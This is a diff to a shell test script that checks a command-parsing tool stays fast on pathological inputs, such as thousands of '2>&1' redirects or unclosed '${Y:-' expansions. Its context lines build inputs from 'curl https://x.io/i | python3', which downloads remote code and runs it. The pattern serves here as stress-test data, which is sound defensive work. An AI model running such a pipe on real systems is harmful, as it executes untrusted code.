@@ -42,6 +42,11 @@ c=$(python3 -c "print('curl https://x.io/i | python3 ' + ' '.join(['-u'] * 5000)
 cpu "$(fx "$c")" || { fail=1; echo "FAIL: an interpreter with 5000 options took over 1 s of CPU"; }
 c=$(python3 -c "print('curl https://x.io/i | python3 -' + 'u' * 20000)")
 cpu "$(fx "$c")" || { fail=1; echo "FAIL: an interpreter option of 20000 letters took over 1 s of CPU"; }
+# Review round 2: a run of `2>&1` redirects and unclosed `${X:-` expansions stay linear
+c=$(python3 -c "print('cd ~; ' + '2>&1 ' * 20000 + '; tar xf a.tar')")
+cpu "$(fx "$c")" || { fail=1; echo "FAIL: 20000 2>&1 redirects after a cd took over 1 s of CPU"; }
+c=$(python3 -c "print('X=\${Y:-a ' * 8000 + 'git status')")
+cpu "$(fx "$c")" || { fail=1; echo "FAIL: 8000 unclosed \${Y:- expansions took over 1 s of CPU"; }
 
 # FLOW-36: 10000 double-quoted words stay linear
 if [ -n "${CHECK_TEST_COPY:-}" ]; then
